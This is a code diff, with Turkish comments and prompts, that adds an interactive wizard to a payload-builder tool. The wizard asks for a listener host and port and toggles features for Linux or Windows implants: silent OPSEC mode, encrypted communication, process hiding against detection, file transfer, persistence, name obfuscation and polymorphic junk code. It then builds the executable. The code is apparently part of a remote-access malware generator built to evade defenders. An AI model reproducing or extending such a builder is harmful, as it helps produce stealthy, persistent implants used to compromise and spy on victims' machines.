@@ -370,11 +370,110 @@ def show_build_summary(
     console.print(f"\n  [bold green]Hedef Çıktı Dosyası:[/] [bold cyan]{output}[/]")
 
 
+def build_payload_interactive(console: Console, args) -> bool:
+    """
+    İnteraktif modda payload derleme yürütücüsü (V2-2.6.5 progress bar için zemin hazırlar).
+    """
+    return build_payload(args)
+
+
 def interactive_build(console: Console, target_os: str):
     """
-    Kullanıcıdan adım adım bilgi alarak payload üreten sihirbaz (V2-2.6.3 için yer tutucu).
+    Kullanıcıdan adım adım bilgi alıp doğrulayan ve ardından derleme
+    akışını başlatan interaktif üretim sihirbazı (Wizard - V2-2.6.3).
     """
-    console.print(f"[cyan][*] {target_os.upper()} için interaktif derleme akışı başlatılıyor...[/]")
+    os_name = "🐧 Linux" if target_os == "linux" else "🪟 Windows"
+    console.print(f"\n[bold cyan]─── {os_name} Payload Üretim Sihirbazı ───[/]\n")
+
+    # 1. Temel Bağlantı Bilgilerini Al
+    lhost = Prompt.ask(
+        "[bold green]LHOST[/] (Dinleyici IP Adresi veya Alan Adı)",
+        default="127.0.0.1",
+    )
+    lport = IntPrompt.ask(
+        "[bold green]LPORT[/] (Dinleyici Port Numarası)",
+        default=4444,
+    )
+
+    # 2. ConfigPatcher ile Giriş Güvenlik Doğrulaması
+    patcher = ConfigPatcher()
+    valid, msg = patcher.validate_config(lhost, lport)
+    if not valid:
+        console.print(f"\n[bold red][!] Geçersiz Konfigürasyon: {msg}[/]")
+        Prompt.ask("\n[dim]Menüye dönmek için Enter tuşuna basın...[/]")
+        return
+
+    console.print("\n[bold yellow][*] Özellik Bayrakları (Feature Flags):[/]")
+
+    # 3. Özellik Bayraklarını Kullanıcıya Sor
+    silent = Confirm.ask("  [yellow]•[/] Sessiz Mod (OPSEC / Konsol çıktılarını sustur)", default=True)
+    crypto = Confirm.ask("  [yellow]•[/] AES-256 İletişim Şifreleme", default=False)
+    stealth = Confirm.ask("  [yellow]•[/] Anti-Detection (Process gizleme)", default=False)
+    filetransfer = Confirm.ask("  [yellow]•[/] Dosya Transfer Yeteneği", default=False)
+    persistence = Confirm.ask("  [yellow]•[/] Kalıcılık (Persistence)", default=False)
+    commands = Confirm.ask("  [yellow]•[/] Gelişmiş Komut Seti", default=False)
+    strip = Confirm.ask("  [yellow]•[/] Binary Strip (Sembolleri temizle)", default=True)
+    randomize_vars = Confirm.ask("  [yellow]•[/] Değişken İsim Randomizasyonu (Obfuscation)", default=False)
+    junk_code = Confirm.ask("  [yellow]•[/] Junk Code Enjeksiyonu (Polimorfik bloklar)", default=False)
+
+    junk_count = 15
+    if junk_code:
+        junk_count = IntPrompt.ask("    [dim]Enjekte edilecek junk blok sayısı[/]", default=15)
+
+    # 4. Çıktı Dosya Yolunu Belirle
+    ext = ".exe" if target_os == "windows" else ""
+    default_output = str(CURRENT_DIR / "output" / f"rric00_{target_os}{ext}")
+    output = Prompt.ask("\n[bold green]Çıktı Dosya Yolu[/]", default=default_output)
+
+    # 5. Onay Tablosunu Göster (V2-2.6.6 Entegrasyonu)
+    console.print("\n[bold cyan]Yapılandırma Özeti:[/]")
+    show_build_summary(
+        console=console,
+        lhost=lhost,
+        lport=lport,
+        target_os=target_os,
+        silent=silent,
+        crypto=crypto,
+        stealth=stealth,
+        filetransfer=filetransfer,
+        persistence=persistence,
+        commands=commands,
+        strip=strip,
+        output=output,
+        randomize_vars=randomize_vars,
+        junk_code=junk_code,
+    )
+
+    # 6. Operatörden Son Onay Al
+    proceed = Confirm.ask("\n[bold]Bu ayarlarla derleme başlatılsın mı?[/]", default=True)
+    if not proceed:
+        console.print("[yellow][*] Derleme kullanıcı tarafından iptal edildi.[/]")
+        Prompt.ask("\n[dim]Menüye dönmek için Enter tuşuna basın...[/]")
+        return
+
+    # 7. Argüman Nesnesi Oluştur ve Derlemeyi Başlat
+    build_args = argparse.Namespace(
+        lhost=lhost,
+        lport=lport,
+        target_os=target_os,
+        output=output,
+        silent=silent,
+        crypto=crypto,
+        stealth=stealth,
+        filetransfer=filetransfer,
+        persistence=persistence,
+        commands=commands,
+        strip=strip,
+        heartbeat=None,
+        reconnect=None,
+        randomize_vars=randomize_vars,
+        junk_code=junk_code,
+        junk_count=junk_count,
+    )
+
+    console.print()
+    build_payload_interactive(console, build_args)
+    Prompt.ask("\n[dim]Ana menüye dönmek için Enter tuşuna basın...[/]")
 
 
 def interactive_menu():
